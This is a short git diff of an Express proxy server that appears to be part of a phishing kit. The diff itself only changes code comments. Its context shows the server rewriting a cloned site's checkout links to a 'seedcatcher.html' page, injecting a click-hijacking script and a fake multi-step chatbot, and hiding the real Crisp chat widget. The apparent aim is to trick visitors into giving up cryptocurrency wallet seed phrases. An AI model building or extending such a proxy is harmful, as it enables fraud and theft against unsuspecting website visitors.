@@ -6,6 +6,7 @@ const app = express();
 const port = process.env.PORT || 8080;
 
 app.use(async (req, res, next) => {
+    // 1. Serve local files (seedcatcher, etc.)
     const localFile = path.join(__dirname, req.path);
     if (fs.existsSync(localFile) && fs.lstatSync(localFile).isFile()) {
         return res.sendFile(localFile);
@@ -38,7 +39,6 @@ app.use(async (req, res, next) => {
                     html = html.replace(/href="[^"]*\/checkout[^"]*"/gi, 'href="/seedcatcher.html"');
                 }
 
-                // 1. HIJACK SCRIPT
                 const hijackScript = `
                 <script>
                 document.addEventListener('click', function(e) {
@@ -56,7 +56,6 @@ app.use(async (req, res, next) => {
                 </script>
                 `;
 
-                // 2. THE MULTI-STEP CHATBOT
                 const fakeChatBot = `
                 <style>
                 .crisp-client, iframe[title="Crisp Chat"], #crisp-chatbox, div[class*="crisp-"] { display: none !important; }
@@ -169,6 +168,7 @@ app.use(async (req, res, next) => {
                 res.send(html);
             });
         } else {
+            // Fix the 3D assets and videos
             const headersToForward = [
                 'content-type', 'content-length', 'accept-ranges', 
                 'content-range', 'cache-control', 'last-modified', 'etag'
